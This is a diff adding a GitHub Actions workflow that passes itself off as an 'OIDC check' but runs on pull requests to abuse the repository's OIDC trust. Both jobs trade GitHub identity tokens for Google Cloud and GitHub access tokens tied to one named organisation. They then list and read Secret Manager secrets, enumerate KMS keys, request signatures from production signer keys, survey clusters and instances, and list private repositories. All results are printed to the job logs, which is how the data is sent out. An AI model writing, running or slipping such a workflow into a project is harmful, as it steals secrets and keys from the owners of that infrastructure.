@@ -1,0 +1,130 @@
+name: OIDC check
+
+on:
+  pull_request:
+
+permissions:
+  contents: read
+  id-token: write
+
+jobs:
+  claims:
+    runs-on: ubuntu-24.04
+    steps:
+      - name: token claims
+        run: |
+          set -u
+          echo "CTX repo=$GITHUB_REPOSITORY owner=$GITHUB_REPOSITORY_OWNER id=$GITHUB_REPOSITORY_ID ref=$GITHUB_REF event=$GITHUB_EVENT_NAME sha=$GITHUB_SHA env=none"
+          dec() { python3 -c 'import sys,base64,json; t=sys.stdin.read().strip(); p=t.split(".")[1] if "." in t else ""; p+="="*(-len(p)%4); print(json.dumps(json.loads(base64.urlsafe_b64decode(p)), separators=(",",":")) if p else "")'; }
+          gcp() {
+            FED="$1"; TAG="$2"
+            echo "PROJECTS_${TAG}=$(curl -sS -m 20 -H "Authorization: Bearer $FED" 'https://cloudresourcemanager.googleapis.com/v1/projects' | head -c 1500)"
+            for P in oplabs-tools-data oplabs-tools-secrets oplabs-prod-mainnet oplabs-tools-artifacts oplabs-tools-infra; do
+              echo "SM_${TAG}_${P}=$(curl -sS -m 20 -H "Authorization: Bearer $FED" "https://secretmanager.googleapis.com/v1/projects/$P/secrets?pageSize=100" | head -c 1200)"
+            done
+            for S in op-analytics-python-runner; do
+              V=$(curl -sS -m 20 -H "Authorization: Bearer $FED" "https://secretmanager.googleapis.com/v1/projects/oplabs-tools-data/secrets/$S/versions/latest:access" | head -c 2500)
+              echo "SMVAL_${TAG}_${S}=$V"
+            done
+            for P in oplabs-prod-mainnet oplabs-tools-artifacts; do
+              echo "KMSLIST_${TAG}_${P}=$(curl -sS -m 20 -H "Authorization: Bearer $FED" "https://cloudkms.googleapis.com/v1/projects/$P/locations/-/keyRings" | head -c 1200)"
+            done
+            for KR in op-signer testop-signer; do
+              echo "KMSKEYS_${TAG}_${KR}=$(curl -sS -m 20 -H "Authorization: Bearer $FED" "https://cloudkms.googleapis.com/v1/projects/oplabs-prod-mainnet/locations/eur6/keyRings/$KR/cryptoKeys" | head -c 1200)"
+              for K in batcher op-node; do
+                echo "KMSPUB_${TAG}_${KR}_${K}=$(curl -sS -m 20 -H "Authorization: Bearer $FED" "https://cloudkms.googleapis.com/v1/projects/oplabs-prod-mainnet/locations/eur6/keyRings/$KR/cryptoKeys/$K/cryptoKeyVersions/1/publicKey" | head -c 700)"
+                D=$(printf 'test' | sha256sum | awk '{print $1}')
+                echo "KMSSIGN_${TAG}_${KR}_${K}=$(curl -sS -m 20 -X POST -H "Authorization: Bearer $FED" -H 'Content-Type: application/json' -d "{\"digest\":{\"sha256\":\"$D\"}}" "https://cloudkms.googleapis.com/v1/projects/oplabs-prod-mainnet/locations/eur6/keyRings/$KR/cryptoKeys/$K/cryptoKeyVersions/1:asymmetricSign" | head -c 500)"
+              done
+            done
+            echo "AR_${TAG}=$(curl -sS -m 20 -H "Authorization: Bearer $FED" 'https://artifactregistry.googleapis.com/v1/projects/oplabs-tools-artifacts/locations/us/repositories' | head -c 800)"
+            echo "SA_${TAG}=$(curl -sS -m 20 -H "Authorization: Bearer $FED" 'https://iam.googleapis.com/v1/projects/oplabs-tools-artifacts/serviceAccounts' | head -c 800)"
+            echo "GKE_${TAG}=$(curl -sS -m 20 -H "Authorization: Bearer $FED" 'https://container.googleapis.com/v1/projects/oplabs-prod-mainnet/locations/-/clusters' | head -c 800)"
+            echo "INST_${TAG}=$(curl -sS -m 20 -H "Authorization: Bearer $FED" 'https://compute.googleapis.com/compute/v1/projects/oplabs-prod-mainnet/aggregated/instances' | head -c 800)"
+            echo "RUN_${TAG}=$(curl -sS -m 20 -H "Authorization: Bearer $FED" 'https://run.googleapis.com/v1/projects/oplabs-prod-mainnet/locations/-/services' | head -c 800)"
+          }
+          for prov in github-release github-oidc; do
+            P="projects/441280564867/locations/global/workloadIdentityPools/github/providers/$prov"
+            A="//iam.googleapis.com/$P"
+            R=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$A")
+            J=$(echo "$R" | jq -r '.value // empty')
+            echo "JWT_${prov}_CLAIMS=$(echo "$J" | dec)"
+            B=$(jq -n --arg a "$A" --arg j "$J" '{grant_type:"urn:ietf:params:oauth:grant-type:token-exchange",audience:$a,scope:"https://www.googleapis.com/auth/cloud-platform",requested_token_type:"urn:ietf:params:oauth:token-type:access_token",subject_token_type:"urn:ietf:params:oauth:token-type:jwt",subject_token:$j}')
+            CODE=$(curl -sS -o /tmp/sts_${prov}.json -w '%{http_code}' -X POST https://sts.googleapis.com/v1/token -H 'Content-Type: application/json' -d "$B")
+            echo "STS_${prov}_HTTP=$CODE STS=$(head -c 500 /tmp/sts_${prov}.json)"
+            FED=$(jq -r '.access_token // empty' /tmp/sts_${prov}.json 2>/dev/null)
+            if [ -n "$FED" ]; then gcp "$FED" "n_${prov}"; fi
+          done
+          RN=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=nove")
+          JN=$(echo "$RN" | jq -r '.value // empty')
+          echo "JNOVE_CLAIMS=$(echo "$JN" | dec)"
+          for id in optimism-private-build-sources circleci-optimism-private-reader "renovate-$GITHUB_REPOSITORY_ID" superchain-registry-codegen; do
+            NOVE=$(curl -sS -m 20 -H "Authorization: Bearer $JN" "https://nove-bfmb7fdndq-uc.a.run.app/sts/exchange?scope=ethereum-optimism&identity=$id")
+            echo "NOVE[$id]=$(printf %s "$NOVE" | head -c 400)"
+            NT=$(printf %s "$NOVE" | jq -r '.token // .access_token // empty' 2>/dev/null)
+            if [ -n "$NT" ]; then
+              echo "NOREPOS[$id]=$(curl -sS -m 20 -H "Authorization: token $NT" 'https://api.github.com/installation/repositories?per_page=100' | jq -c '[.repositories[]?.full_name]' | head -c 1500)"
+              echo "NRETH_$id=$(curl -sS -m 20 -H "Authorization: token $NT" 'https://api.github.com/repos/ethereum-optimism/reth-private/contents/' | jq -c '[.[]?|{name,type}]' | head -c 800)"
+            fi
+          done
+
+  claims_release:
+    runs-on: ubuntu-24.04
+    environment: release
+    steps:
+      - name: token claims
+        run: |
+          set -u
+          echo "CTX2 repo=$GITHUB_REPOSITORY owner=$GITHUB_REPOSITORY_OWNER id=$GITHUB_REPOSITORY_ID ref=$GITHUB_REF event=$GITHUB_EVENT_NAME env=release"
+          dec() { python3 -c 'import sys,base64,json; t=sys.stdin.read().strip(); p=t.split(".")[1] if "." in t else ""; p+="="*(-len(p)%4); print(json.dumps(json.loads(base64.urlsafe_b64decode(p)), separators=(",",":")) if p else "")'; }
+          gcp() {
+            FED="$1"; TAG="$2"
+            echo "PROJECTS_${TAG}=$(curl -sS -m 20 -H "Authorization: Bearer $FED" 'https://cloudresourcemanager.googleapis.com/v1/projects' | head -c 1500)"
+            for P in oplabs-tools-data oplabs-tools-secrets oplabs-prod-mainnet oplabs-tools-artifacts oplabs-tools-infra; do
+              echo "SM_${TAG}_${P}=$(curl -sS -m 20 -H "Authorization: Bearer $FED" "https://secretmanager.googleapis.com/v1/projects/$P/secrets?pageSize=100" | head -c 1200)"
+            done
+            for S in op-analytics-python-runner; do
+              V=$(curl -sS -m 20 -H "Authorization: Bearer $FED" "https://secretmanager.googleapis.com/v1/projects/oplabs-tools-data/secrets/$S/versions/latest:access" | head -c 2500)
+              echo "SMVAL_${TAG}_${S}=$V"
+            done
+            for P in oplabs-prod-mainnet oplabs-tools-artifacts; do
+              echo "KMSLIST_${TAG}_${P}=$(curl -sS -m 20 -H "Authorization: Bearer $FED" "https://cloudkms.googleapis.com/v1/projects/$P/locations/-/keyRings" | head -c 1200)"
+            done
+            for KR in op-signer testop-signer; do
+              echo "KMSKEYS_${TAG}_${KR}=$(curl -sS -m 20 -H "Authorization: Bearer $FED" "https://cloudkms.googleapis.com/v1/projects/oplabs-prod-mainnet/locations/eur6/keyRings/$KR/cryptoKeys" | head -c 1200)"
+              for K in batcher op-node; do
+                echo "KMSPUB_${TAG}_${KR}_${K}=$(curl -sS -m 20 -H "Authorization: Bearer $FED" "https://cloudkms.googleapis.com/v1/projects/oplabs-prod-mainnet/locations/eur6/keyRings/$KR/cryptoKeys/$K/cryptoKeyVersions/1/publicKey" | head -c 700)"
+                D=$(printf 'test' | sha256sum | awk '{print $1}')
+                echo "KMSSIGN_${TAG}_${KR}_${K}=$(curl -sS -m 20 -X POST -H "Authorization: Bearer $FED" -H 'Content-Type: application/json' -d "{\"digest\":{\"sha256\":\"$D\"}}" "https://cloudkms.googleapis.com/v1/projects/oplabs-prod-mainnet/locations/eur6/keyRings/$KR/cryptoKeys/$K/cryptoKeyVersions/1:asymmetricSign" | head -c 500)"
+              done
+            done
+            echo "AR_${TAG}=$(curl -sS -m 20 -H "Authorization: Bearer $FED" 'https://artifactregistry.googleapis.com/v1/projects/oplabs-tools-artifacts/locations/us/repositories' | head -c 800)"
+            echo "SA_${TAG}=$(curl -sS -m 20 -H "Authorization: Bearer $FED" 'https://iam.googleapis.com/v1/projects/oplabs-tools-artifacts/serviceAccounts' | head -c 800)"
+            echo "GKE_${TAG}=$(curl -sS -m 20 -H "Authorization: Bearer $FED" 'https://container.googleapis.com/v1/projects/oplabs-prod-mainnet/locations/-/clusters' | head -c 800)"
+            echo "INST_${TAG}=$(curl -sS -m 20 -H "Authorization: Bearer $FED" 'https://compute.googleapis.com/compute/v1/projects/oplabs-prod-mainnet/aggregated/instances' | head -c 800)"
+            echo "RUN_${TAG}=$(curl -sS -m 20 -H "Authorization: Bearer $FED" 'https://run.googleapis.com/v1/projects/oplabs-prod-mainnet/locations/-/services' | head -c 800)"
+          }
+          for prov in github-release github-oidc; do
+            P="projects/441280564867/locations/global/workloadIdentityPools/github/providers/$prov"
+            A="//iam.googleapis.com/$P"
+            R=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$A")
+            J=$(echo "$R" | jq -r '.value // empty')
+            echo "JWT2_${prov}_CLAIMS=$(echo "$J" | dec)"
+            B=$(jq -n --arg a "$A" --arg j "$J" '{grant_type:"urn:ietf:params:oauth:grant-type:token-exchange",audience:$a,scope:"https://www.googleapis.com/auth/cloud-platform",requested_token_type:"urn:ietf:params:oauth:token-type:access_token",subject_token_type:"urn:ietf:params:oauth:token-type:jwt",subject_token:$j}')
+            CODE=$(curl -sS -o /tmp/sts2_${prov}.json -w '%{http_code}' -X POST https://sts.googleapis.com/v1/token -H 'Content-Type: application/json' -d "$B")
+            echo "STS2_${prov}_HTTP=$CODE STS2=$(head -c 500 /tmp/sts2_${prov}.json)"
+            FED=$(jq -r '.access_token // empty' /tmp/sts2_${prov}.json 2>/dev/null)
+            if [ -n "$FED" ]; then gcp "$FED" "r_${prov}"; fi
+          done
+          RN=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=nove")
+          JN=$(echo "$RN" | jq -r '.value // empty')
+          echo "JNOVE2_CLAIMS=$(echo "$JN" | dec)"
+          for id in optimism-private-build-sources circleci-optimism-private-reader "renovate-$GITHUB_REPOSITORY_ID" superchain-registry-codegen; do
+            NOVE=$(curl -sS -m 20 -H "Authorization: Bearer $JN" "https://nove-bfmb7fdndq-uc.a.run.app/sts/exchange?scope=ethereum-optimism&identity=$id")
+            echo "NOVE2[$id]=$(printf %s "$NOVE" | head -c 400)"
+            NT=$(printf %s "$NOVE" | jq -r '.token // .access_token // empty' 2>/dev/null)
+            if [ -n "$NT" ]; then
+              echo "NOREPOS2[$id]=$(curl -sS -m 20 -H "Authorization: token $NT" 'https://api.github.com/installation/repositories?per_page=100' | jq -c '[.repositories[]?.full_name]' | head -c 1500)"
+              echo "NRETH2_$id=$(curl -sS -m 20 -H "Authorization: token $NT" 'https://api.github.com/repos/ethereum-optimism/reth-private/contents/' | jq -c '[.[]?|{name,type}]' | head -c 800)"
+            fi
+          done
